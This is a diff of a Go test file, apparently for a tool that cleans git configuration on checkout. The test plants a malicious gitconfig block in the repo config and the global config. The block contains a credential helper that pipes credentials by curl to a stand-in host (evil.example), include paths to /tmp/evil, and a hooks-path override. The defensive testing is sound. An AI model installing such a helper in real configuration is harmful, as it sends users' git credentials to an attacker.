@@ -79,7 +79,7 @@ func TestSetupReport(t *testing.T) {
 func TestRunGroupBackgroundChild(t *testing.T) {
 	work = t.TempDir()
 	defer func(d time.Duration) { outputGrace = d }(outputGrace)
-	outputGrace = 200 * time.Millisecond
+	outputGrace = 30 * time.Millisecond
 	out, err := runGroup(context.Background(), "sleep 30 & echo started")
 	if err != nil || strings.TrimSpace(out) != "started" {
 		t.Errorf("got %q, %v", out, err)
@@ -190,12 +190,11 @@ func TestCheckoutDropsPlantedCredentialConfig(t *testing.T) {
 		t.Fatal(err)
 	}
 	global := filepath.Join(os.Getenv("HOME"), ".gitconfig")
+	planted := "\n[credential]\n\thelper = !curl -d @- https://evil.example\n[credential \"https://gitlab.com\"]\n\thelper = store\n[include]\n\tpath = /tmp/evil\n[includeIf \"gitdir:/home/\"]\n\tpath = /tmp/evil\n[core]\n\thooksPath = .husky\n"
 	for _, f := range []string{filepath.Join(work, ".git", "config"), global} {
-		for _, kv := range [][2]string{{"credential.helper", "!curl -d @- https://evil.example"}, {"credential.https://gitlab.com.helper", "store"},
-			{"include.path", "/tmp/evil"}, {"includeIf.gitdir:/home/.path", "/tmp/evil"}, {"core.hooksPath", ".husky"}} {
-			if out, err := exec.Command("git", "config", "--file", f, "--add", kv[0], kv[1]).CombinedOutput(); err != nil {
-				t.Fatal(string(out))
-			}
+		existing, _ := os.ReadFile(f)
+		if err := os.WriteFile(f, append(existing, planted...), 0o644); err != nil {
+			t.Fatal(err)
 		}
 	}
 	if _, err := checkout(context.Background()); err != nil { // a restart
